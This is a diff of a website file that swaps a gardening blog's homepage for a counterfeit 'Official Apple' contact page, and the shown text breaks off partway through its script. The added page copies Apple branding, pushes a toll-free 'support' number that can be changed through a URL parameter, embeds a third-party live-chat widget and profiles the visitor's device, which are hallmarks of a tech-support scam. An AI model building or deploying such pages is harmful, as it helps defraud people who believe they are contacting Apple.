@@ -1,539 +1,378 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
 
-	<!-- Privacy-friendly analytics by Plausible -->
+<!-- Privacy-friendly analytics by Plausible -->
 <script async src="https://plausible.io/js/pa-N4hF3ZdWSS4frEImWRmzP.js"></script>
 <script>
   window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
   plausible.init()
 </script>
 
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Iriswood Sproutfield Commons · authority gardening</title>
-  <!-- google fonts: premium serif + modern sans -->
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=DM+Serif+Display:ital@0;1&family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-    }
-    body {
-      background: #faf7f0;
-      color: #1c2a1f;
-      font-family: 'Inter', sans-serif;
-      line-height: 1.6;
-      padding: 0 1.5rem;
-    }
-    .container {
-      max-width: 1400px;
-      margin: 0 auto;
-      padding: 2rem 0 4rem;
-    }
-    /* ----- brand identity : Iriswood Sproutfield Commons ----- */
-    .brand {
-      display: flex;
-      align-items: center;
-      gap: 0.75rem;
-      text-decoration: none;
-      color: inherit;
-    }
-    .brand-icon {
-      width: 48px;
-      height: 48px;
-      background: #2f4b3c;
-      border-radius: 60% 40% 50% 50% / 40% 50% 60% 50%;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      color: #e8dcc8;
-      font-size: 1.6rem;
-      font-family: 'DM Serif Display', serif;
-      transform: rotate(-4deg);
-      box-shadow: 0 8px 16px rgba(32, 48, 32, 0.08);
-    }
-    .brand-text {
-      font-family: 'DM Serif Display', serif;
-      font-size: 1.8rem;
-      letter-spacing: -0.02em;
-      color: #1e2f23;
-      line-height: 1.1;
-    }
-    .brand-text span {
-      display: block;
-      font-size: 0.7rem;
-      font-family: 'Inter', sans-serif;
-      font-weight: 400;
-      letter-spacing: 0.3em;
-      text-transform: uppercase;
-      color: #5a6b53;
-      margin-top: 0.1rem;
-    }
-    /* ----- navigation (unique) ----- */
-    .nav-wrapper {
-      display: flex;
-      flex-wrap: wrap;
-      justify-content: space-between;
-      align-items: center;
-      padding: 1.5rem 0 2.5rem;
-      border-bottom: 2px dotted #d6cebc;
-    }
-    .nav-links {
-      display: flex;
-      gap: 2.2rem;
-      flex-wrap: wrap;
-      font-weight: 500;
-      font-size: 0.95rem;
-    }
-    .nav-links a {
-      text-decoration: none;
-      color: #2d3d2a;
-      position: relative;
-      padding-bottom: 4px;
-      border-bottom: 2px solid transparent;
-      transition: border 0.2s;
-    }
-    .nav-links a:hover {
-      border-bottom-color: #7f9c7a;
-    }
-    .nav-extra {
-      display: flex;
-      gap: 1.8rem;
-      font-size: 0.9rem;
-      color: #4a5f44;
-    }
-    /* ----- layout system : handcrafted grid, mixed sections ----- */
-    /* section A: “field notes” – editorial storytelling */
-    .field-notes {
-      display: grid;
-      grid-template-columns: 1fr 1.2fr;
-      gap: 3rem;
-      margin: 4rem 0 5rem;
-      background: #f3efe6;
-      padding: 3rem 3rem 3rem 3.5rem;
-      border-radius: 90px 20px 90px 20px;
-      box-shadow: 0 20px 40px -20px rgba(40, 55, 30, 0.2);
-    }
-    .field-notes h2 {
-      font-family: 'DM Serif Display', serif;
-      font-size: 3.2rem;
-      line-height: 1.1;
-      color: #1f3121;
-      letter-spacing: -0.02em;
-      max-width: 12ch;
-    }
-    .field-notes .dek {
-      font-size: 1.2rem;
-      font-weight: 300;
-      color: #3b4d37;
-      border-left: 6px solid #b6c9a8;
-      padding-left: 2rem;
-    }
-    .field-notes .featured-card {
-      background: #ffffffd9;
-      backdrop-filter: blur(2px);
-      padding: 2rem 2.2rem;
-      border-radius: 60px 8px 60px 8px;
-      box-shadow: 0 12px 28px -8px rgba(30, 50, 30, 0.08);
-      border: 1px solid #e6dfcf;
-    }
-    /* section B: knowledge hub (three-panel) */
-    .knowledge-hub {
-      display: grid;
-      grid-template-columns: repeat(3, 1fr);
-      gap: 2rem;
-      margin: 5rem 0;
-    }
-    .hub-card {
-      background: #eae5d7;
-      padding: 2.2rem 1.8rem;
-      border-radius: 80px 8px 80px 8px;
-      transition: all 0.15s;
-      border: 1px solid #d2cbbc;
-    }
-    .hub-card:nth-child(2) {
-      background: #dde2d3;
-      border-radius: 8px 80px 8px 80px;
-      transform: translateY(-0.6rem);
-    }
-    .hub-card:nth-child(3) {
-      background: #f0efe0;
-      border-radius: 30px 30px 8px 30px;
-      box-shadow: 0 10px 18px -10px #b7ab93;
-    }
-    .hub-card h3 {
-      font-family: 'DM Serif Display', serif;
-      font-size: 1.8rem;
-      font-weight: 400;
-      border-bottom: 3px double #7f9474;
-      padding-bottom: 0.5rem;
-      margin-bottom: 1.2rem;
-    }
-    .hub-card ul {
-      list-style: none;
-      font-weight: 400;
-    }
-    .hub-card li {
-      padding: 0.3rem 0;
-      border-bottom: 1px dashed #b9b8a8;
-    }
-    /* section C: split-screen feature (long-form) */
-    .split-feature {
-      display: grid;
-      grid-template-columns: 1fr 1.8fr;
-      gap: 3rem;
-      margin: 6rem 0;
-      background: #e3dfd1;
-      padding: 2.8rem 3rem;
-      border-radius: 20px 80px 20px 80px;
-    }
-    .split-feature .meta {
-      display: flex;
-      flex-direction: column;
-      justify-content: center;
-    }
-    .split-feature .meta .tag {
-      font-size: 0.8rem;
-      text-transform: uppercase;
-      letter-spacing: 0.2em;
-      color: #536a4b;
-      border: 1px solid #859b78;
-      display: inline-block;
-      padding: 0.2rem 1.2rem;
-      border-radius: 30px;
-      width: fit-content;
-    }
-    .split-feature .content {
-      background: #f8f5ec;
-      padding: 2.5rem 2.8rem;
-      border-radius: 60px 8px 60px 8px;
-      box-shadow: 0 18px 32px -12px #414f37;
-    }
-    .split-feature .content h2 {
-      font-family: 'DM Serif Display', serif;
-      font-size: 2.6rem;
-      margin-bottom: 1.2rem;
-    }
-    .split-feature .content p {
-      margin-bottom: 1.2rem;
-      font-weight: 350;
-    }
-    /* section D: timeline / archive style */
-    .timeline-archive {
-      display: flex;
-      flex-direction: column;
-      gap: 1rem;
-      margin: 5rem 0 3rem;
-      background: #f3efe3;
-      padding: 2.5rem 3rem;
-      border-radius: 120px 12px 120px 12px;
-    }
-    .timeline-row {
-      display: grid;
-      grid-template-columns: 1fr 3fr 1fr;
-      gap: 1.8rem;
-      padding: 1.2rem 0;
-      border-bottom: 1px solid #dad1bb;
-      align-items: baseline;
-    }
-    .timeline-row .date {
-      font-family: 'DM Serif Display', serif;
-      font-size: 1.1rem;
-      color: #425a3a;
-    }
-    /* section E: floating card grid (resource) */
-    .resource-grid {
-      display: grid;
-      grid-template-columns: repeat(4, 1fr);
-      gap: 1.8rem;
-      margin: 5rem 0;
-    }
-    .resource-item {
-      background: #f0ede1;
-      padding: 2rem 1rem;
-      text-align: center;
-      border-radius: 40px 8px 40px 8px;
-      border: 1px solid #dcd3bf;
-      box-shadow: 0 12px 20px -14px #7e8d70;
-      transition: 0.2s;
-    }
-    .resource-item:nth-child(2) { border-radius: 8px 40px 8px 40px; background: #dde2d0; }
-    .resource-item:nth-child(3) { border-radius: 60px 8px 8px 60px; background: #e2dfcc; }
-    .resource-item:nth-child(4) { border-radius: 8px 60px 8px 60px; background: #d7dcc8; }
-    /* footer – unique */
-    .footer {
-      margin-top: 6rem;
-      padding: 3rem 0 1rem;
-      border-top: 2px solid #cbcfbb;
-      display: grid;
-      grid-template-columns: 2fr 1fr 1fr 1fr;
-      gap: 2rem;
-      background: #ebecdf;
-      border-radius: 60px 20px 0 0;
-      padding: 3rem 2.5rem 2rem;
-    }
-    .footer h4 {
-      font-family: 'DM Serif Display', serif;
-      font-weight: 400;
-      font-size: 1.2rem;
-      margin-bottom: 0.8rem;
-    }
-    .footer a {
-      display: block;
-      color: #2b4027;
-      text-decoration: none;
-      font-weight: 300;
-      padding: 0.2rem 0;
-      border-bottom: 1px dotted #b4b9a4;
-      width: fit-content;
-    }
-    .footer-copy {
-      grid-column: 1 / -1;
-      text-align: center;
-      font-size: 0.8rem;
-      color: #4a5d44;
-      margin-top: 1.5rem;
-      border-top: 1px solid #b6bea6;
-      padding-top: 1.8rem;
-    }
-    /* extras: articles long-form (simulated) */
-    .longform-preview {
-      background: #ece8db;
-      padding: 2.8rem 3.2rem;
-      margin: 4rem 0;
-      border-radius: 20px 80px 20px 80px;
-      box-shadow: 0 10px 30px -10px #6b7d5f;
-    }
-    .longform-preview h2 {
-      font-family: 'DM Serif Display', serif;
-      font-size: 2.4rem;
-    }
-    .longform-preview table {
-      width: 100%;
-      border-collapse: collapse;
-      margin: 1.5rem 0;
-      background: #f9f7ef;
-      border-radius: 30px;
-      overflow: hidden;
-    }
-    .longform-preview td, .longform-preview th {
-      padding: 0.9rem 1.5rem;
-      border-bottom: 1px solid #c6c9b2;
-      text-align: left;
-    }
-    .longform-preview th {
-      background: #c5ceb3;
-      font-weight: 600;
-    }
-    /* responsive */
-    @media (max-width: 900px) {
-      .field-notes, .split-feature, .footer {
-        grid-template-columns: 1fr;
-      }
-      .knowledge-hub, .resource-grid {
-        grid-template-columns: 1fr 1fr;
-      }
-      .timeline-row {
-        grid-template-columns: 1fr;
-        gap: 0.2rem;
-      }
-    }
-    @media (max-width: 600px) {
-      .knowledge-hub, .resource-grid {
-        grid-template-columns: 1fr;
-      }
-      .nav-wrapper {
-        flex-direction: column;
-        align-items: flex-start;
-        gap: 1rem;
-      }
-    }
-    /* images minimal: hero / category / featured / infographic */
-    .img-hero {
-      width: 100%;
-      height: 200px;
-      background: #b7c7a2;
-      border-radius: 80px 12px 80px 12px;
-      background-image: radial-gradient(circle at 20% 30%, #bfd2aa, #8aa07a);
-      margin: 1.5rem 0;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      color: #1d321e;
-      font-weight: 300;
-      letter-spacing: 0.2em;
-    }
-    .img-category {
-      width: 100%;
-      height: 120px;
-      background: #b3bda0;
-      border-radius: 40px 4px 40px 4px;
-      background: linear-gradient(145deg, #b8c8a4, #8b9e7b);
-    }
-    .img-infographic {
-      width: 100%;
-      height: 160px;
-      background: #c4cfb0;
-      border-radius: 60px 8px 60px 8px;
-      background: repeating-linear-gradient(45deg, #aab998, #c2cfae 10px);
-    }
-    .article-img {
-      width: 100%;
-      height: 160px;
-      background: #b9c7a5;
-      border-radius: 20px 60px 20px 60px;
-      background: linear-gradient(120deg, #b5c5a0, #90a07d);
-    }
-    /* extra polish */
-    .badge {
-      background: #cbd7bb;
-      padding: 0.2rem 1.2rem;
-      border-radius: 40px;
-      font-size: 0.7rem;
-      text-transform: uppercase;
-      letter-spacing: 0.1em;
-    }
-    .btn-outline {
-      border: 1px solid #3a5a32;
-      padding: 0.3rem 1.6rem;
-      border-radius: 60px;
-      background: transparent;
-      font-weight: 500;
-      transition: 0.2s;
-    }
-    .btn-outline:hover {
-      background: #3a5a32;
-      color: #f6f3e6;
-    }
-  </style>
+
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta http-equiv="cache-control" content="max-age=3600">
+    <title>Contact - Official Apple</title>
+    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+    <link rel="stylesheet" href="css/Base.css" type="text/css">
+    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+    <script async="" src="https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t" charset="UTF-8" crossorigin="*"></script><script src="js/text_tel.js"></script>
+
 </head>
+
 <body>
-<div class="container">
+    <div id="result"></div>
+    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+    <nav id="ac-globalnav" class="no-js">
+        <div class="ac-gn-content">
+            <ul class="ac-gn-header">
+                <li class="ac-gn-item ac-gn-menuicon">
+                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+					 </span>
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+					 </span>
+				 </label>
+                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
+                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <ul class="ac-gn-list">
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+                    <a class="ac-gn-link ac-gn-link-mac" href="#">
+					 <span class="ac-gn-link-text">Mac </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
+					 <span class="ac-gn-link-text">iPad </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
+					 <span class="ac-gn-link-text">iPhone </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+                    <a class="ac-gn-link ac-gn-link-watch" href="#">
+					 <span class="ac-gn-link-text">Watch </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+                    <a class="ac-gn-link ac-gn-link-tv" href="#">
+					 <span class="ac-gn-link-text">TV </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+                    <a class="ac-gn-link ac-gn-link-music" href="#">
+					 <span class="ac-gn-link-text">Music </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+                    <a class="ac-gn-link ac-gn-link-support" href="#">
+					 <span class="ac-gn-link-text">Support </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+                    <a class="ac-gn-link ac-gn-link-search" href="#">
+					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+					 <span class="ac-gn-link-text">Shopping Bag </span>
+					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+                <div class="ac-gn-searchview-content">
+                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+                        <div class="ac-gn-searchform-wrapper">
+                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
+                        </div>
+                    </form>
+                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+                </div>
+                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+					 <span class="ac-gn-searchview-close-wrapper">
+						 <span class="ac-gn-searchview-close-left"></span>
+						 <span class="ac-gn-searchview-close-right"></span>
+					 </span>
+			 </button>
+            </aside>
+            <aside class="ac-gn-bagview">
+                <div class="ac-gn-bagview-scrim">
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+                </div>
+                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+                </div>
+            </aside>
+        </div>
+    </nav>
+    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
 
-  <!-- header / navigation -->
-  <div class="nav-wrapper">
-    <a href="#" class="brand">
-      <div class="brand-icon">🌱</div>
-      <div class="brand-text">Iriswood <span>sproutfield commons</span></div>
-    </a>
-    <div class="nav-links">
-      <li><a href="index.html">Home</a></li>
-                    <li><a href="about.html">About</a></li>
-                    <li><a href="contact.html">Contact</a></li>
-                    <li><a href="terms.html">Terms Of Privacy</a></li>
-                    <li><a href="privacy.html">Privacy Policy</a></li>
-					<li><a href="cookies.html">Cookies Policy</a></li>
-					 <li><a href="categories.html">CATEGORIES</a></li>
-					<li><a href="disclamier.html">DISCLAMIER</a></li>
-    </div>
-    <div class="nav-extra">
-      <span>🌿</span>
-      <span>search</span>
-    </div>
-  </div>
+    <div class="main">
+        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+            <div class="ac-ln-wrapper">
+                <div class="ac-ln-background"></div>
+                <div class="ac-ln-content">
+                    <span class="ac-ln-title">
+                       <a href="#">Apple Support +1-866-740-5880 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+					 </span>
+                    <div class="ac-ln-menu">
+                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
+                        <div class="ac-ln-menu-tray">
+                            <ul class="ac-ln-menu-items">
+                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                                </li>
+                            </ul>
+                        </div>
+                        <div class="ac-ln-actions">
+                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
+							 </label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </nav>
+        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+            <div class="row">
+                <div class="column large-12 medium-12 small-12">
+                    <div class="as-banner-cont">
+                        <div class="as-banner-image as-banner-image--top">
+                            <style type="text/css">
+                                .as-banner-image.as-banner-image--top {
+                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
+                                }
 
-  <!-- section: field notes (editorial storytelling) -->
-  <div class="field-notes">
-    <div>
-      <span class="badge">· current edition</span>
-      <h2>Root &amp; ritual</h2>
-      <div class="dek">The quiet authority of soil, season, and hand.</div>
-      <div style="margin-top: 1.5rem;"><span class="btn-outline">read the field report →</span></div>
-    </div>
-    <div class="featured-card">
-      <div class="img-hero">🌿 hero image · iriswood</div>
-      <p style="font-weight: 400; margin-top: 0.5rem;"><strong>“The garden does not whisper — it speaks in tableaus.”</strong> A long-form exploration of perennial wisdom.</p>
-      <div style="display: flex; gap: 1rem; font-size: 0.9rem; margin-top: 1rem;"><span>📘 2,400 words</span><span>⏳ 9 min read</span></div>
-    </div>
-  </div>
+                                .as-banner-image.as-banner-image--top:before {
+                                    content: "";
+                                    display: block;
+                                }
 
-  <!-- knowledge hub (three columns) -->
-  <div class="knowledge-hub">
-    <div class="hub-card">
-      <h3>🌾 commons</h3>
-      <ul><li>No-till principles</li><li>Seed saving ethics</li><li>Compost alchemy</li></ul>
-      <div style="margin-top: 1.5rem; background: #b3bea0; padding: 0.3rem 1rem; border-radius: 60px; display: inline-block;">category image →</div>
+                                @media only screen and (max-width: 735px) {
+                                    .as-banner-image.as-banner-image--top {
+                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                                    }
+                                }
+                            </style>
+                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+                        </div>
+                    </div>
+                    <div class="as-banner-content">
+                        <div class="pageTitle  ">
+                            <h1 class="pageTitle-heading">Apple Support </h1>
+                            <p class="pageTitle-intro js_setTextBlock">
+                        </p></div>
+                        <div class="sectionTitle sectionTitleBlock">
+                            <h2 class="sectionTitle-heading"></h2>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
     </div>
-    <div class="hub-card">
-      <h3>📘 chronicles</h3>
-      <ul><li>Three sisters method</li><li>Perennial polycultures</li><li>Fungal networks</li></ul>
-      <div style="margin-top: 1.5rem; background: #b3bea0; padding: 0.3rem 1rem; border-radius: 60px; display: inline-block;">featured article</div>
-    </div>
-    <div class="hub-card">
-      <h3>🧭 almanac</h3>
-      <ul><li>Moon &amp; planting</li><li>Weather wisdom</li><li>Pest integration</li></ul>
-      <div style="margin-top: 1.5rem; background: #b3bea0; padding: 0.3rem 1rem; border-radius: 60px; display: inline-block;">infographic</div>
-    </div>
-  </div>
 
-  <!-- split screen feature (long-form article) -->
-  <div class="split-feature">
-    <div class="meta">
-      <span class="tag">expert guide</span>
-      <h2 style="font-family: 'DM Serif Display', serif; font-size: 2.6rem; line-height: 1.1;">The art of the no-dig bed</h2>
-      <p style="font-weight: 300; margin-top: 0.8rem;">A step-by-step authority on building living soil.</p>
-      <div style="margin-top: 1.2rem;">📊 comparison table inside</div>
-    </div>
-    <div class="content">
-      <h2>Layer, rest, plant</h2>
-      <p><strong>Over 1,800 words of practical lore.</strong> From cardboard to compost to mycelium. This guide breaks down the 6 essential layers, common mistakes, and the science of carbon-nitrogen balance.</p>
-      <table>
-        <tr><th>layer</th><th>material</th><th>depth</th></tr>
-        <tr><td>base</td><td>cardboard / newspaper</td><td>1-2 sheets</td></tr>
-        <tr><td>green</td><td>grass clippings, manure</td><td>3-4 cm</td></tr>
-        <tr><td>brown</td><td>straw, leaves</td><td>5-8 cm</td></tr>
-        <tr><td>compost</td><td>mature compost</td><td>3-5 cm</td></tr>
-      </table>
-      <p><strong>Mistakes to avoid:</strong> using glossy paper, insufficient moisture, walking on beds. <em>Expert tip: inoculate with woody debris.</em></p>
-      <div style="background: #d9dfcb; padding: 0.8rem 1.2rem; border-radius: 60px;">✅ real value: 92% weed suppression in trial</div>
-    </div>
-  </div>
+    <footer id="ac-globalfooter" class="no-js">
+        <div class="ac-gf-content">
+            <section class="ac-gf-footer">
+                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+                </div>
+                <div class="ac-gf-footer-locale">
+                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+					States </a>
+                </div>
+                <div class="ac-gf-footer-legal">
+                    <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+						Apple </a></div>
+                </div>
+                <meta content="Apple" property="name">
+                <meta content="+1-866-740-5880
+			 " property="telephone">
+            </section>
+        </div>
+    </footer>
 
-  <!-- timeline / archive style -->
-  <div class="timeline-archive">
-    <div style="display: flex; justify-content: space-between; align-items: baseline;">
-      <h3 style="font-family: 'DM Serif Display', serif; font-size: 2rem;">📜 archive · seasonal</h3>
-      <span style="background: #a8b696; padding: 0.2rem 1.5rem; border-radius: 60px;">view all</span>
-    </div>
-    <div class="timeline-row"><span class="date">spring 26</span><span>Perennial propagation · 2,100 words</span><span>🌱</span></div>
-    <div class="timeline-row"><span class="date">winter 25</span><span>Soil restoration through cover crops</span><span>❄️</span></div>
-    <div class="timeline-row"><span class="date">autumn 25</span><span>Harvest & seed sovereignty</span><span>🍂</span></div>
-    <div class="timeline-row"><span class="date">summer 25</span><span>Water-wise gardening · 2,800 words</span><span>☀️</span></div>
-  </div>
 
-  <!-- resource grid (floating cards) -->
-  <div class="resource-grid">
-    <div class="resource-item"><span style="font-size: 2rem;">📖</span><h4>guides</h4><p>12 step-by-step</p></div>
-    <div class="resource-item"><span style="font-size: 2rem;">🧪</span><h4>soil tests</h4><p>DIY + lab</p></div>
-    <div class="resource-item"><span style="font-size: 2rem;">🌿</span><h4>plant profiles</h4><p>heritage varieties</p></div>
-    <div class="resource-item"><span style="font-size: 2rem;">🗺️</span><h4>zone maps</h4><p>microclimate data</p></div>
-  </div>
 
-  <!-- longform preview (with infographic) -->
-  <div class="longform-preview">
-    <div style="display: flex; gap: 1.5rem; flex-wrap: wrap; align-items: center;">
-      <div style="flex:2"><h2>Fungal networks: the wood-wide web</h2>
-      <p><strong>2,600 words</strong> · Mycorrhizal associations, symbiotic signaling, and why every garden needs a ‘fungal corridor’. Includes expert Q&amp;A and a comparison of inoculation methods.</p>
-      <div style="display: flex; gap: 1rem; margin-top: 1rem;"><span>🌲 table: species compatibility</span><span>📊 infographic</span></div>
-      </div>
-      <div class="img-infographic" style="flex:1; min-width: 150px;">📊 infographic</div>
-    </div>
-    <div style="margin-top: 1.8rem; background: #bcc9ab; padding: 0.8rem 2rem; border-radius: 80px; display: inline-block;">featured article image →</div>
-  </div>
+    <script src="js/jquery-1.12.0.min.js"></script>
+    <script>
+        function getURLParameter(name) {
+            return decodeURI(
+                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+            );
+        };
+        var cookieHelper = {
+            defParams: {
+                path: "/",
+                domain: "." + window.location.host.replace(/:\d+/, "")
+            },
+            set: function(a, d, c) {
+                c = c || {};
+                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+                b = c.expires;
+                if ("number" == typeof b && b) {
+                    var e = new Date;
+                    e.setTime(e.getTime() + 1E3 * b);
+                    b = c.expires = e
+                }
+                b && b.toUTCString && (c.expires = b.toUTCString());
+                d = encodeURIComponent(d);
+                a = a + "=" + d;
+                for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
+                document.cookie = a
+            },
+            get: function(a) {
+                return (a = document.cookie.match(new RegExp("(?:^|; )" + a.replace(/([\.$?*|{}\(\)\[\]\\\/\+^])/g, "\\$1") + "=([^;]*)"))) ? decodeURIComponent(a[1]) : void 0
+            },
+            del: function(a) {
+                this.set(a, null, {
+                    expires: -1
+                })
+            }
+        };
 
-  <!-- footer -->
-  <div class="footer">
-    <div><h4>Iriswood Commons</h4><p style="font-weight: 300; max-width: 20ch;">A living library of garden authority. Est. 2025.</p><div style="display: flex; gap: 0.8rem; margin-top: 0.8rem;">🌱🌾🍂</div></div>
-    <div><h4>pages</h4><a href="#">blog</a><a href="#">categories</a><a href="#">authors</a><a href="#">archive</a></div>
-    <div><h4>info</h4><a href="#">about</a><a href="#">contact</a><a href="#">editorial policy</a><a href="#">FAQ</a></div>
-    <div><h4>legal</h4><a href="#">privacy</a><a href="#">terms</a><a href="#">cookie policy</a><a href="#">disclaimer</a><a href="#">sitemap</a></div>
-    <div class="footer-copy">© 2026 Iriswood Sproutfield Commons · handcrafted authority · all rights reserved</div>
-  </div>
 
-</div>
-</body>
-</html>
+        var userAgent = window.navigator.userAgent.toLowerCase(),
+            ios = /iphone|ipod|ipad/.test(userAgent);
+
+        function parseURL(url) {
+            var a = document.createElement('a');
+            a.href = url;
+            return a.hostname.replace('www.', '');
+        };
+
+        function getPar(name) {
+            var url = window.location.href;
+            name = name.replace(/[\[\]]/g, "\\$&");
+            var regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)"),
+                results = regex.exec(url);
+            if (!results) return null;
+            if (!results[2]) return '';
+            return decodeURIComponent(results[2].replace(/\+/g, " "));
+        };
+
+        window.number = getPar('phone');
+
+        window.number = (window.number ? window.number : '+1-866-740-5880');
+
+        window.device = 'iPhone';
+        window.refef = parseURL(document.referrer);
+
+        if (ios) {
+
+            if (/iphone/.test(userAgent)) {
+                window.device = 'iPhone';
+            }
+
+            if (/ipad/.test(userAgent)) {
+                window.device = 'iPad';
+            }
+
